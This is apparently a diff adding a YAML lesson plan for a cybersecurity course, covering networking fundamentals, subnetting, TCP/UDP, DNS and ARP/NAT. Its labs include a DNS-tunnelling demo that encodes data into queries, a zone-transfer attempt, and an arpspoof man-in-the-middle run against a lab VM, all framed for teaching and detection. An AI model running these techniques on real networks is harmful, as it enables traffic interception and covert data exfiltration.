@@ -1,0 +1,564 @@
+- day: 16
+  title: Networking Fundamentals — OSI and TCP/IP
+  hook: Every attack travels over a network. Today you learn the models that explain how data moves — and where each attack and defense fits.
+  level: Beginner
+  time: 75 min
+  lab: Linux VM
+  goals:
+    - Describe the 7 layers of the OSI model and the 4 layers of TCP/IP
+    - Explain encapsulation — how data becomes segments, packets and frames
+    - Map common protocols and devices to their layers
+    - Map attacks and defenses to the layer they target
+    - See encapsulation for yourself with ip and tcpdump
+  why:
+    - Shared language | We talk about layer 7 firewalls and layer 2 attacks every day — you need the vocabulary.
+    - Faster troubleshooting | Working up the layers finds network problems quickly.
+    - Attacks live at every layer | From ARP spoofing at layer 2 to SQL injection at layer 7.
+  concepts:
+    - type: table
+      eyebrow: OSI model
+      title: The seven OSI layers
+      head: [Layer, Name, Examples, Attacks]
+      widths: [1.1, 2.6, 4.4, 4.03]
+      rows:
+        - 7 | Application | HTTP, DNS, SMTP, SSH | SQL injection, XSS, phishing
+        - 6 | Presentation | TLS encryption, encoding | SSL stripping, weak ciphers
+        - 5 | Session | Sessions, RPC | Session hijacking
+        - 4 | Transport | TCP, UDP, ports | SYN floods, port scanning
+        - 3 | Network | IP, ICMP, routing | IP spoofing, ICMP tunnelling
+        - 2 | Data link | Ethernet, MAC, switches, ARP | ARP spoofing, MAC flooding, VLAN hopping
+        - 1 | Physical | Cables, radio, fibre | Wiretaps, jamming, rogue devices
+    - type: compare
+      eyebrow: Two models
+      title: OSI versus TCP/IP
+      labels: [OSI (7 layers), TCP/IP (4 layers)]
+      left:
+        - A teaching and troubleshooting model
+        - Splits application, presentation and session
+        - Splits data link and physical
+        - Used when people say layer 7 or layer 2
+      right:
+        - The model the internet actually runs on
+        - Application layer covers OSI 5, 6 and 7
+        - Transport (TCP/UDP) and Internet (IP)
+        - Link layer covers OSI 1 and 2
+    - type: steps
+      eyebrow: Encapsulation
+      title: How data travels down the stack
+      steps:
+        - Data | Your app creates an HTTP request
+        - Segment | TCP adds source and destination ports
+        - Packet | IP adds source and destination IP addresses
+        - Frame | Ethernet adds MAC addresses and a checksum
+        - Bits | The NIC sends signals on the wire or radio
+    - type: cards
+      eyebrow: Devices
+      title: Which device works at which layer
+      cards:
+        - Hub (layer 1) | Repeats everything to every port. Obsolete — and easy to sniff.
+        - Switch (layer 2) | Forwards frames by MAC address. Supports VLANs.
+        - Router (layer 3) | Forwards packets between networks by IP address.
+        - Firewall (3–4) | Allows or blocks by IP, port and protocol.
+        - NGFW / WAF (layer 7) | Inspects application content — URLs, payloads, users.
+        - Load balancer (4 or 7) | Spreads traffic across servers; often terminates TLS.
+  labs:
+    - title: Inspect your network stack
+      goal: Find the information each layer uses on your own VM.
+      code: |
+        # Layer 2 — MAC addresses
+        ip link show
+        # Layer 3 — IP addresses and routes
+        ip -br addr
+        ip route
+        # Layer 4 — listening TCP and UDP ports
+        ss -tuln
+        # Layer 7 — make an HTTP request
+        curl -sI https://example.com | head -3
+    - title: Watch encapsulation with tcpdump
+      goal: One web request, every layer visible.
+      code: |
+        sudo apt install -y tcpdump
+        # -e shows MAC addresses (layer 2), -n shows IPs and ports
+        sudo tcpdump -i any -e -n -c 6 port 80 &
+        curl -s http://example.com > /dev/null
+        > 52:54:00:12:34:56 > 52:55:0a:00:02:02, IPv4, 10.0.2.15.44122 > 93.184.215.14.80: Flags [S]
+  do:
+    - Troubleshoot bottom-up — cable, link, IP, port, app
+    - Learn the layer for every attack you study
+    - Use the OSI numbers precisely when you write reports
+    - Draw your lab network with layers in mind
+  avoid:
+    - Memorising layers without examples
+    - Assuming a firewall stops application attacks
+    - Skipping layer 1 and 2 problems — they still happen
+    - Confusing MAC addresses with IP addresses
+  cheat:
+    - ip link / ip -br addr ~~ Interfaces, MAC and IP addresses
+    - ip route ~~ Routing table and default gateway
+    - ss -tuln ~~ Listening TCP and UDP ports
+    - sudo tcpdump -i any -e -n ~~ Capture with MAC and numeric output
+    - curl -sI URL ~~ HTTP response headers only
+  quiz:
+    - At which OSI layer does ARP spoofing happen? | Layer 2 — data link.
+    - What does TCP add during encapsulation? | Source and destination ports, sequence numbers and flags — creating a segment.
+    - Why can’t a basic layer 3–4 firewall stop SQL injection? | The attack is inside allowed application traffic (layer 7) on a permitted port like 443.
+  challenge: Pick 10 attacks you have heard of and map each to its OSI layer with one defense at that layer.
+  deliver: A table in days/day-016/osi-attacks.md.
+
+- day: 17
+  title: IP Addressing, Subnetting and CIDR
+  hook: Firewall rules, cloud VPCs and scan targets are all written in CIDR. Master subnetting once and it pays off every single day.
+  level: Beginner
+  time: 90 min
+  lab: Linux VM and paper
+  goals:
+    - Read IPv4 addresses in binary and dotted decimal
+    - Calculate network, broadcast and usable hosts for any CIDR block
+    - Recognise private, loopback, link-local and special ranges
+    - Explain IPv6 basics and why it matters to security
+    - Use ipcalc and Python to check your answers
+  why:
+    - Firewall rules use CIDR | One wrong prefix can open a rule to the whole internet.
+    - Cloud is all subnets | AWS VPCs, Azure VNets and Kubernetes pods are designed with CIDR.
+    - Scanning and scoping | Pentest scope documents list targets as CIDR ranges — scan outside them and you break the law.
+  concepts:
+    - type: cards
+      eyebrow: Addresses
+      title: Anatomy of an IPv4 address
+      cards:
+        - 32 bits | Four octets, each 0–255 — 192.168.1.10.
+        - Network and host | The prefix length says how many bits belong to the network.
+        - CIDR notation | 192.168.1.0/24 means the first 24 bits are the network.
+        - Subnet mask | /24 is 255.255.255.0 — the same idea written differently.
+        - Usable hosts | 2 to the power of host bits, minus 2 (network and broadcast).
+        - Gateway | Usually the first usable address — the router for that subnet.
+    - type: table
+      eyebrow: Cheat table
+      title: CIDR sizes worth memorising
+      head: [CIDR, Mask, Addresses, Typical use]
+      widths: [1.6, 3.0, 2.2, 5.33]
+      monoFirst: true
+      rows:
+        - /32 | 255.255.255.255 | 1 | A single host in a firewall rule
+        - /30 | 255.255.255.252 | 4 (2 usable) | Point-to-point router links
+        - /24 | 255.255.255.0 | 256 (254 usable) | Office or lab subnet
+        - /20 | 255.255.240.0 | 4,096 | Cloud subnet
+        - /16 | 255.255.0.0 | 65,536 | A whole VPC
+        - /0 | 0.0.0.0 | Everything | The whole internet — be careful in rules
+    - type: table
+      eyebrow: Special ranges
+      title: Ranges every analyst must recognise
+      head: [Range, Meaning]
+      widths: [4.0, 8.13]
+      monoFirst: true
+      rows:
+        - 10.0.0.0/8 | Private (RFC 1918)
+        - 172.16.0.0/12 | Private (RFC 1918) — 172.16 to 172.31
+        - 192.168.0.0/16 | Private (RFC 1918)
+        - 127.0.0.0/8 | Loopback — the machine itself
+        - 169.254.0.0/16 | Link-local; 169.254.169.254 is the cloud metadata service (Day 79)
+        - 100.64.0.0/10 | Carrier-grade NAT — common with mobile ISPs and Tailscale
+    - type: points
+      eyebrow: IPv6
+      title: IPv6 and security
+      points:
+        - 128-bit addresses written in hex, like 2001:db8::1
+        - "Every interface gets a link-local fe80:: address automatically"
+        - Many networks run IPv6 without anyone monitoring it
+        - Firewalls must have IPv6 rules too — attackers use the forgotten stack
+        - Subnets are huge (/64), so blind scanning is impractical; attackers harvest addresses from DNS and logs
+      key: If IPv6 is enabled on a host and nobody wrote IPv6 firewall rules, you may have a wide-open back door.
+  labs:
+    - title: Calculate subnets with ipcalc
+      goal: Do it on paper first, then check yourself.
+      code: |
+        sudo apt install -y ipcalc
+        ipcalc 192.168.10.77/26
+        > Network:   192.168.10.64/26
+        > Broadcast: 192.168.10.127
+        > HostMin:   192.168.10.65   HostMax: 192.168.10.126
+        # Split a /24 into four /26 subnets
+        ipcalc 10.0.0.0/24 -s 60 60 60 60
+    - title: Do it in Python
+      goal: The ipaddress module is perfect for scripts and scope checks.
+      code: |
+        python3 - << 'EOF'
+        | import ipaddress
+        | net = ipaddress.ip_network("10.20.0.0/22")
+        | print(net.num_addresses, net.netmask, net.broadcast_address)
+        | print([str(s) for s in net.subnets(new_prefix=24)])
+        | print(ipaddress.ip_address("10.20.3.9") in net)
+        | EOF
+        > 1024 255.255.252.0 10.20.3.255
+    - title: Check IPv6 on your VM
+      goal: Is IPv6 active — and is anything listening on it?
+      code: |
+        ip -6 addr show
+        ping -6 -c 2 ::1
+        ss -tuln -6
+        # Which firewall rules exist for IPv6?
+        sudo ip6tables -L -n 2>/dev/null || sudo nft list ruleset | grep -i ip6
+  do:
+    - Write the smallest CIDR that does the job
+    - Double-check /0 and /8 in any rule
+    - Include IPv6 in firewall and monitoring plans
+    - Validate pentest scope ranges with a script
+  avoid:
+    - Allowing 0.0.0.0/0 to SSH or RDP
+    - Overlapping cloud VPC ranges you may need to peer later
+    - Ignoring IPv6 because nobody uses it
+    - Scanning outside the agreed scope
+  cheat:
+    - ipcalc NET/CIDR ~~ Network, broadcast and host range
+    - "python3 -c 'import ipaddress' ~~ Subnet maths in scripts"
+    - ip -6 addr ~~ IPv6 addresses on this host
+    - ping -6 HOST ~~ Test IPv6 connectivity
+    - 2^(32 - prefix) ~~ Number of addresses in a block
+  quiz:
+    - How many usable hosts are in a /27? | 30 — 32 addresses minus network and broadcast.
+    - Is 172.20.5.4 a private address? | Yes — it is inside 172.16.0.0/12.
+    - Why is 169.254.169.254 interesting in cloud attacks? | It is the instance metadata service, which can expose cloud credentials via SSRF.
+  challenge: Design a lab addressing plan — a 10.50.0.0/16 VPC split into public, private, database and management subnets with room to grow.
+  deliver: A CIDR plan table and a quick diagram in days/day-017.
+
+- day: 18
+  title: TCP, UDP, Ports and the Three-Way Handshake
+  hook: Every connection starts with a handshake, and every scanner abuses it. Learn how TCP and UDP really behave — and what a port scan looks like on the wire.
+  level: Beginner
+  time: 75 min
+  lab: Linux VMs
+  goals:
+    - Compare TCP and UDP and when each is used
+    - Explain the three-way handshake and connection teardown
+    - Read TCP flags — SYN, ACK, FIN, RST, PSH, URG
+    - Know the well-known ports security people meet daily
+    - Capture a handshake and see open versus closed ports
+  why:
+    - Scans are handshake tricks | Nmap’s SYN scan works by never finishing the handshake.
+    - DoS attacks abuse it | SYN floods exhaust servers by leaving half-open connections.
+    - Alert triage | Knowing port 445 or 3389 on sight speeds up every investigation.
+  concepts:
+    - type: compare
+      eyebrow: Transport protocols
+      title: TCP versus UDP
+      labels: [TCP, UDP]
+      left:
+        - Connection-oriented with a handshake
+        - Reliable — retransmits lost data, keeps order
+        - Used by HTTP, SSH, SMB, RDP, databases
+        - Easier to filter and track statefully
+      right:
+        - Connectionless — just send datagrams
+        - Fast, no delivery guarantee
+        - Used by DNS, NTP, SNMP, DHCP, VoIP and QUIC
+        - Source IPs are easy to spoof — enables amplification DDoS
+    - type: steps
+      eyebrow: Handshake
+      title: The three-way handshake
+      steps:
+        - SYN | Client asks to connect and sends its starting sequence number
+        - SYN-ACK | Server agrees and sends its own sequence number
+        - ACK | Client confirms — the connection is established
+        - Data | Both sides exchange data with PSH and ACK
+        - FIN or RST | Graceful close with FIN, or abrupt reset with RST
+    - type: table
+      eyebrow: Ports
+      title: Ports you should recognise instantly
+      head: [Port, Service, Security note]
+      widths: [1.6, 3.2, 7.33]
+      monoFirst: true
+      rows:
+        - 21 / 22 / 23 | FTP / SSH / Telnet | FTP and Telnet send passwords in clear text
+        - 25 / 587 | SMTP | Mail relays, spoofing
+        - 53 | DNS | Tunnelling and exfiltration
+        - 80 / 443 | HTTP / HTTPS | Most web attacks
+        - 135 / 139 / 445 | RPC / NetBIOS / SMB | Lateral movement, ransomware spread
+        - 389 / 636 / 88 | LDAP / LDAPS / Kerberos | Active Directory
+        - 1433 / 3306 / 5432 | MSSQL / MySQL / PostgreSQL | Never expose to the internet
+        - 3389 / 5985 | RDP / WinRM | Top initial access and remote admin targets
+    - type: cards
+      eyebrow: Port states
+      title: What a scanner sees
+      cards:
+        - Open | SYN gets SYN-ACK back — a service is listening.
+        - Closed | SYN gets RST back — host is up, nothing listening.
+        - Filtered | No reply or an ICMP error — a firewall dropped it.
+        - UDP open or filtered | No reply is ambiguous — UDP scanning is slow and uncertain.
+  labs:
+    - title: See listening ports and connections
+      goal: Know which process owns which port.
+      code: |
+        sudo ss -tulpn
+        sudo ss -tanp state established
+        # Which port does a service use?
+        grep -w 3389 /etc/services
+        > ms-wbt-server   3389/tcp
+    - title: Capture a full handshake
+      goal: Run tcpdump in one terminal and connect in another.
+      code: |
+        python3 -m http.server 8000 &
+        sudo tcpdump -i lo -n 'tcp port 8000' -c 10 &
+        curl -s http://127.0.0.1:8000 > /dev/null
+        > 127.0.0.1.51234 > 127.0.0.1.8000: Flags [S]
+        > 127.0.0.1.8000 > 127.0.0.1.51234: Flags [S.]
+        > 127.0.0.1.51234 > 127.0.0.1.8000: Flags [.]
+    - title: Open versus closed ports
+      goal: An open port completes the handshake; a closed one answers with RST.
+      code: |
+        # Open port — connection succeeds
+        nc -vz 127.0.0.1 8000
+        > Connection to 127.0.0.1 8000 port [tcp/*] succeeded!
+        # Closed port — RST, connection refused
+        nc -vz 127.0.0.1 8001
+        > connect to 127.0.0.1 port 8001 (tcp) failed: Connection refused
+        sudo tcpdump -i lo -n 'tcp[tcpflags] & tcp-rst != 0' -c 2
+  do:
+    - Close every port you don’t need
+    - Learn the top 25 ports by heart
+    - Use ss -tulpn on every server you touch
+    - Prefer encrypted protocols — SSH, HTTPS, LDAPS
+  avoid:
+    - Exposing databases, SMB or RDP to the internet
+    - Assuming UDP services are harmless
+    - Using Telnet or FTP for anything sensitive
+    - Changing ports and calling it security
+  cheat:
+    - sudo ss -tulpn ~~ Listening ports with process names
+    - nc -vz HOST PORT ~~ Test whether a TCP port is open
+    - nc -u -vz HOST PORT ~~ Test a UDP port (unreliable)
+    - sudo tcpdump 'tcp[tcpflags] & tcp-syn != 0' ~~ Capture SYN packets
+    - grep -w PORT /etc/services ~~ Look up a well-known port
+  quiz:
+    - What are the three packets in a TCP handshake? | SYN, SYN-ACK, ACK.
+    - What does a closed TCP port reply to a SYN? | A RST (reset) packet.
+    - Why do DDoS amplification attacks use UDP? | UDP has no handshake, so the source IP can be spoofed to the victim’s address.
+  challenge: Capture a handshake, an RST and a FIN teardown in one tcpdump session and label each packet.
+  deliver: A screenshot or pcap plus annotations in days/day-018.
+
+- day: 19
+  title: DNS Deep Dive
+  hook: DNS is the internet’s phone book — and one of attackers’ favourite tools for phishing, tunnelling and hijacking. Learn to query it, read it and abuse-proof it.
+  level: Beginner–Intermediate
+  time: 90 min
+  lab: Linux VM
+  goals:
+    - Explain recursive and iterative resolution and the role of each server
+    - Read the common record types — A, AAAA, CNAME, MX, TXT, NS, PTR, SOA
+    - Query DNS with dig and nslookup like a pro
+    - Recognise DNS attacks — spoofing, tunnelling, hijacking and typosquatting
+    - Understand DNS over HTTPS, DNSSEC and protective DNS
+  why:
+    - Every attack touches DNS | Phishing domains, malware command-and-control and data exfiltration all rely on it.
+    - Huge source of evidence | DNS logs show which machine contacted which domain, even inside encrypted traffic.
+    - Takeovers are common | Dangling CNAME records let attackers take over company subdomains.
+  concepts:
+    - type: steps
+      eyebrow: Resolution
+      title: What happens when you visit a website
+      steps:
+        - Stub resolver | Your OS checks its cache and hosts file, then asks the resolver
+        - Recursive resolver | Your ISP, company or 1.1.1.1 does the hard work
+        - Root server | Points to the .com TLD servers
+        - TLD server | Points to the domain’s authoritative servers
+        - Authoritative | Returns the final answer, cached for its TTL
+    - type: table
+      eyebrow: Records
+      title: DNS record types and why attackers care
+      head: [Record, Purpose, Security angle]
+      widths: [1.6, 4.6, 5.93]
+      monoFirst: true
+      rows:
+        - A / AAAA | Name to IPv4 / IPv6 | Where a phishing domain is hosted
+        - CNAME | Alias to another name | Dangling CNAMEs enable subdomain takeover
+        - MX | Mail servers for a domain | Email security posture
+        - TXT | Free text | SPF, DMARC, verification tokens (Day 95)
+        - NS | Authoritative name servers | Domain hijacking changes these
+        - PTR | IP to name (reverse) | Attribution of scanning IPs
+        - SOA | Zone authority details | Serial numbers and admin contact
+    - type: cards
+      eyebrow: Attacks
+      title: How DNS gets abused
+      cards:
+        - Cache poisoning | Inject false answers into a resolver so users go to the attacker.
+        - DNS tunnelling | Hide data or C2 traffic in queries like encoded.data.evil.com.
+        - Domain hijacking | Take over the registrar account and change the NS records.
+        - Subdomain takeover | Claim the cloud resource a forgotten CNAME still points to.
+        - Typosquatting | Register lookalike domains such as paypa1.com.
+        - Zone transfer leak | Misconfigured AXFR reveals every hostname.
+    - type: compare
+      eyebrow: Defenses
+      title: Protecting and monitoring DNS
+      labels: [Protect, Monitor]
+      left:
+        - DNSSEC signs records so tampering is detectable
+        - Registrar lock and MFA on domain accounts
+        - Protective DNS that blocks known-bad domains
+        - Clean up CNAMEs when you delete cloud resources
+      right:
+        - Log every query (Sysmon 22, resolver logs, Zeek)
+        - Alert on very long or high-entropy subdomains
+        - Watch newly registered domains in your traffic
+        - DoH can bypass corporate DNS — control it by policy
+  labs:
+    - title: Query DNS with dig
+      goal: dig is the analyst’s DNS tool. +short gives clean answers.
+      code: |
+        dig example.com A +short
+        dig example.com MX +short
+        dig example.com TXT +short
+        dig example.com NS +short
+        # Reverse lookup
+        dig -x 8.8.8.8 +short
+        > dns.google.
+    - title: Follow a resolution end to end
+      goal: +trace walks from the root servers down, just like a resolver.
+      code: |
+        dig +trace example.com | grep -E "IN\s+(NS|A)" | head
+        # Ask a specific resolver, then check the TTL
+        dig @1.1.1.1 example.com +noall +answer
+        # Test a zone transfer against a deliberately open training server
+        dig axfr @nsztm1.digi.ninja zonetransfer.me | head
+    - title: Spot DNS tunnelling patterns
+      goal: Generate suspicious-looking queries and see them in a capture.
+      code: |
+        sudo tcpdump -i any -n port 53 -c 6 &
+        for c in $(echo "secret-data-123" | base32 | tr -d '=' | fold -w 20); do
+        | dig +short $c.example.com > /dev/null; done
+        # Long, random-looking labels in many queries = investigate
+  do:
+    - Enable DNSSEC and registrar lock on your domains
+    - Log DNS queries centrally
+    - Audit CNAME records regularly
+    - Use a protective DNS resolver
+  avoid:
+    - Allowing zone transfers to anyone
+    - Leaving CNAMEs pointing at deleted cloud resources
+    - Ignoring DNS because it’s just lookups
+    - Letting endpoints bypass company DNS unnoticed
+  cheat:
+    - dig NAME TYPE +short ~~ Clean DNS answer for a record type
+    - dig -x IP ~~ Reverse lookup
+    - dig +trace NAME ~~ Follow resolution from the root
+    - dig @SERVER NAME ~~ Ask a specific resolver
+    - dig axfr @NS DOMAIN ~~ Attempt a zone transfer
+    - nslookup NAME ~~ Quick lookup, also on Windows
+    - resolvectl status ~~ Which DNS servers Linux is using
+  quiz:
+    - Which record type do SPF and DMARC policies use? | TXT records.
+    - What is subdomain takeover? | Claiming a deleted cloud resource that a company’s CNAME still points to, so the attacker serves content on their subdomain.
+    - How might DNS tunnelling look in logs? | Many queries with long, random-looking subdomains to the same domain.
+  challenge: Do a full DNS profile of a domain you own, or zonetransfer.me — all record types, name servers, mail setup and SPF/DMARC.
+  deliver: dns-profile.md in days/day-019 with findings and one recommendation.
+
+- day: 20
+  title: DHCP, ARP, NAT and Routing
+  hook: The quiet protocols that glue networks together are also the easiest to abuse on a local network. Learn how they work — and how attackers hijack them.
+  level: Beginner–Intermediate
+  time: 75 min
+  lab: Two Linux VMs
+  goals:
+    - Explain the DHCP DORA process and its risks
+    - Describe how ARP maps IP addresses to MAC addresses
+    - Explain NAT, port forwarding and why NAT is not a firewall
+    - Read a routing table and trace a packet’s path
+    - Detect ARP spoofing in your lab
+  why:
+    - Local attacks start here | Rogue DHCP and ARP spoofing let an attacker on the LAN intercept traffic.
+    - Cloud and home networks use NAT | Understanding it explains why some attacks work from inside but not outside.
+    - Routing mistakes leak data | Wrong routes send sensitive traffic where it shouldn’t go.
+  concepts:
+    - type: steps
+      eyebrow: DHCP
+      title: DHCP in four steps — DORA
+      steps:
+        - Discover | Client broadcasts looking for a DHCP server
+        - Offer | Server offers an IP, gateway and DNS server
+        - Request | Client asks for the offered settings
+        - Acknowledge | Server confirms the lease
+    - type: cards
+      eyebrow: ARP
+      title: How ARP works — and breaks
+      cards:
+        - Who has? | A host broadcasts asking which MAC owns an IP, such as the gateway.
+        - Reply | The owner answers with its MAC; the asker caches it.
+        - No authentication | Anyone can send fake replies — ARP trusts everyone.
+        - ARP spoofing | The attacker claims to be the gateway and becomes man-in-the-middle.
+        - Defenses | Dynamic ARP Inspection, static ARP for critical hosts, network segmentation.
+        - Detection | Two IPs with one MAC, or a gateway MAC that suddenly changes.
+    - type: compare
+      eyebrow: NAT
+      title: What NAT does and doesn’t do
+      labels: [NAT does, NAT doesn’t]
+      left:
+        - Lets many private IPs share one public IP
+        - Rewrites source addresses and ports outbound
+        - Port forwarding exposes an inside service deliberately
+        - Hides internal addressing from the internet
+      right:
+        - Inspect or block malicious content
+        - Stop outbound malware connections
+        - Protect forwarded ports
+        - Replace a real firewall
+    - type: points
+      eyebrow: Routing
+      title: Reading a routing table
+      points:
+        - The default route (0.0.0.0/0) catches everything without a more specific route
+        - The most specific prefix wins — a /24 beats a /16
+        - Each route has a next hop (gateway) and an outgoing interface
+        - traceroute shows every router hop between you and a destination
+        - Attackers with control of routes, such as via BGP hijacking, can redirect whole networks
+      key: When traffic goes the wrong way, read the routing table first — the answer is usually there.
+  labs:
+    - title: Watch DHCP and ARP on your VM
+      goal: See your lease and your ARP cache.
+      code: |
+        # Current DHCP lease details
+        sudo journalctl -u systemd-networkd --no-pager | grep -i dhcp | tail -5
+        ip -br addr
+        # ARP / neighbour cache
+        ip neigh
+        > 10.10.10.1 dev eth0 lladdr 52:54:00:12:35:00 REACHABLE
+        sudo tcpdump -i eth0 -n arp -c 4
+    - title: Read routes and trace a path
+      goal: Follow your packets hop by hop.
+      code: |
+        ip route
+        > default via 10.10.10.1 dev eth0
+        ip route get 8.8.8.8
+        traceroute -n 8.8.8.8
+        # Which public IP does NAT give you?
+        curl -s https://ifconfig.me; echo
+    - title: Detect ARP spoofing in the lab
+      goal: Only on your isolated lab network — Kali attacks the Ubuntu VM.
+      code: |
+        # On Kali — pretend to be the gateway for the victim
+        sudo apt install -y dsniff
+        sudo arpspoof -i eth0 -t 10.10.10.5 10.10.10.1
+        # On the Ubuntu victim — the gateway MAC changes to Kali’s
+        ip neigh show 10.10.10.1
+        # Detection — install arpwatch and read its alerts
+        sudo apt install -y arpwatch && sudo journalctl -u arpwatch -f
+  do:
+    - Enable DHCP snooping and Dynamic ARP Inspection on switches
+    - Segment networks so LAN attacks stay contained
+    - Use encrypted protocols so interception yields little
+    - Monitor gateway MAC changes
+  avoid:
+    - Treating NAT as a firewall
+    - Flat networks where every device sees every other
+    - Port-forwarding RDP or databases from home routers
+    - Running ARP spoofing outside your own lab
+  cheat:
+    - ip neigh ~~ ARP and neighbour cache
+    - arp -a ~~ ARP cache (Windows and older Linux)
+    - ip route / ip route get IP ~~ Routes and the path to one IP
+    - traceroute -n HOST / tracert HOST ~~ Hop-by-hop path
+    - sudo tcpdump -n arp ~~ Watch ARP traffic
+    - curl ifconfig.me ~~ Your public (post-NAT) IP
+  quiz:
+    - What do the letters DORA stand for? | Discover, Offer, Request, Acknowledge.
+    - Why can ARP be spoofed so easily? | ARP has no authentication, so hosts accept any reply.
+    - Does NAT block malware calling out to the internet? | No. NAT only rewrites addresses; outbound connections pass straight through.
+  challenge: Run arpspoof in your lab, catch it with arpwatch or tcpdump, and write the detection logic a SOC rule should use.
+  deliver: Evidence screenshots and your detection rule in plain English in days/day-020.
